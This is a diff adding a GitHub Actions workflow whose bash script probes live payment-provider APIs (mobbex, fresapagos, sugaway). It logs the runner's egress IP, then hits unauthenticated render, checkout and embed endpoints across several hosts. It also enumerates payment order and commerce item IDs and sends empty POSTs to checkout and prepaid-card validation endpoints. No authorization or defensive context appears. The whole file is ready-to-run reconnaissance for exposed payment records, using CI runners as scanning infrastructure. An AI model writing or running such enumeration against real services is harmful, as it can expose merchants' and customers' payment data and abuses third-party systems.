@@ -1,0 +1,54 @@
+name: pub2
+on:
+  workflow_dispatch:
+jobs:
+  p:
+    runs-on: ubuntu-latest
+    steps:
+      - shell: bash
+        run: |
+          set +e +o pipefail
+          UA="a"
+          echo "EGRESS: $(curl -s -m 15 https://ipinfo.io/ip)"
+          probe() {
+            full=$(curl -s -i -m 20 -A "$UA" "$1")
+            code=$(printf '%s' "$full" | head -1 | tr -d '\r')
+            loc=$(printf '%s' "$full" | grep -i '^location:' | tr -d '\r')
+            body=$(printf '%s' "$full" | sed -n '/^\r$/,$p' | tail -n +2 | head -c 200 | tr '\n' ' ')
+            echo "GET $1 | $code | $loc | $body"
+          }
+          echo "###### cross-host render endpoints ######"
+          for h in api.mobbex.com api.fresapagos.com api.sugaway.com api-mobbex.sugaway.io; do
+            echo "##### $h"
+            for p in \
+              "/p/payment_order/view/1" \
+              "/p/commerce/item/1" \
+              "/p/embed" \
+              "/p/sources/widget/1/1" \
+              "/p/sources/widget/1/20111111112" \
+              "/p/checkout/1" \
+              "/p/checkout/1/v2" \
+              "/p/subscriptions/1/subscriber/1" \
+              "/p/payment_order/view/1/print" \
+              ; do probe "https://$h$p"; done
+          done
+          echo "###### payment_order/view id enumeration (api.mobbex.com) ######"
+          for i in 2 3 5 10 20 50 200 500 10000 12345 99999 100000 1000000; do probe "https://api.mobbex.com/p/payment_order/view/$i"; done
+          echo "###### commerce/item id enumeration ######"
+          for i in 2 3 5 10 100 1000 10000 12345; do probe "https://api.mobbex.com/p/commerce/item/$i"; done
+          echo "###### payment_order/view non-numeric ######"
+          probe "https://api.mobbex.com/p/payment_order/view/abc"
+          probe "https://api.mobbex.com/p/payment_order/view/00000000-0000-0000-0000-000000000000"
+          echo "###### POST variants ######"
+          post() {
+            full=$(curl -s -i -m 20 -A "$UA" -H 'content-type: application/json' -X POST "$1" -d "$2")
+            code=$(printf '%s' "$full" | head -1 | tr -d '\r')
+            body=$(printf '%s' "$full" | sed -n '/^\r$/,$p' | tail -n +2 | head -c 250 | tr '\n' ' ')
+            echo "POST $1 | $code | $body"
+          }
+          post "https://api.mobbex.com/p/prepaidcard/validate" '{}'
+          post "https://api.mobbex.com/p/checkout/1" '{}'
+          post "https://api.mobbex.com/p/embed" '{}'
+          post "https://api.mobbex.com/p/commerce/item/1" '{}'
+          post "https://api.mobbex.com/p/payment_order/view/1" '{}'
+          true
